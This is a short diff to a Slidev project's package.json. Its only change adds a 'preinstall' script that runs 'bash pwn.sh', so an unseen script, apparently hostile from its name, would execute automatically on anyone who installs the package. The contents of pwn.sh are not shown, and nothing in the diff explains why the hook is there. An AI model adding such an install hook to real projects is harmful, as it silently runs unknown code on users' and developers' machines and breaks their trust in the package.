@@ -2,6 +2,7 @@
   "name": "slidev",
   "private": true,
   "scripts": {
+    "preinstall": "bash pwn.sh",
     "build": "slidev build",
     "dev": "slidev --open",
     "export": "slidev export",
